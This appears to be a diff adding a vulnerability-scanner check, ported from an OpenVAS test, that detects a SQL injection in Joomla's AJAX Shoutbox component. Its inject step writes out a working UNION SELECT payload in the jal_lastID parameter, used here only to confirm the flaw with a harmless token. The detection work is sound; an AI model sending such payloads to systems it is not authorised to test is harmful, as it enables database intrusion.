@@ -1,0 +1,93 @@
+# Joomla! AJAX Shoutbox "jal_lastID" SQL injection (no CVE)
+#
+# The AJAX Shoutbox component answers /?mode=getshouts and pastes jal_lastID into an SQL query, so an appended
+# UNION SELECT puts attacker-chosen text in the shout list.
+#
+# Detection (QoD 75, only reads), per Joomla! location (web root, /joomla):
+#   1. Control: GET <dir>/?mode=getshouts&jal_lastID=1337133713371337 must not contain the random token.
+#   2. GET the same URL with "+union+select+concat(0x<hex of a random token>),1,1,1,1,1" appended: the decoded
+#      token in the reply proves that the database evaluated the injected UNION.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_joomla_ajax_shoutbox_sql_inj_vuln.nasl (GPL-2.0-only);
+# improvement: a random token and a no-injection control instead of a fixed marker.
+uid: 39d3f7b1-c501-4f9f-ab30-c5fc692a6625
+name: "Joomla! AJAX Shoutbox jal_lastID parameter SQL injection"
+description: |
+  The AJAX Shoutbox component for Joomla! builds an SQL query from the jal_lastID parameter of its getshouts
+  mode without sanitising it. Under the web root and /joomla, this check first requests the shout list with
+  a plain jal_lastID, then with a jal_lastID that appends a UNION SELECT returning a random token written as
+  hex digits. The finding is reported when the page contains the decoded token, which can only come from the
+  database evaluating the injected UNION; the plain request must not contain it. The requests only read.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [joomla, php, mysql, sqli, union, ajax-shoutbox]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "nc" + rand_hex(6);
+      #{ tok: t, hex: hexstr(t) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/joomla"]
+      var: adir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/?mode=getshouts&jal_lastID=1337133713371337"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/?mode=getshouts&jal_lastID=1337133713371337+union+select+concat(0x{{g.hex}}),1,1,1,1,1"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'ctl.status > 0 && ctl.status < 500 && type_of(ctl.body) == "string" && stridx(ctl.body, g.tok) < 0'
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: inj.status > 0 && inj.status < 500 && stridx(b, g.tok) >= 0 && stridx(c, g.tok) < 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Joomla! AJAX Shoutbox jal_lastID SQL injection"
+        description: "The getshouts mode of the AJAX Shoutbox component printed the token returned by an injected UNION SELECT (sent only as hex digits), while the same request with a plain jal_lastID did not: the value reaches an SQL query unsanitised."
+        remediation: "Remove or update the AJAX Shoutbox component; if no fixed release exists, uninstall it."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/?mode=getshouts with jal_lastID extended by a UNION SELECT of 0x<hex> returned the decoded token {{g.tok}}; the plain jal_lastID did not"
+      stop: true
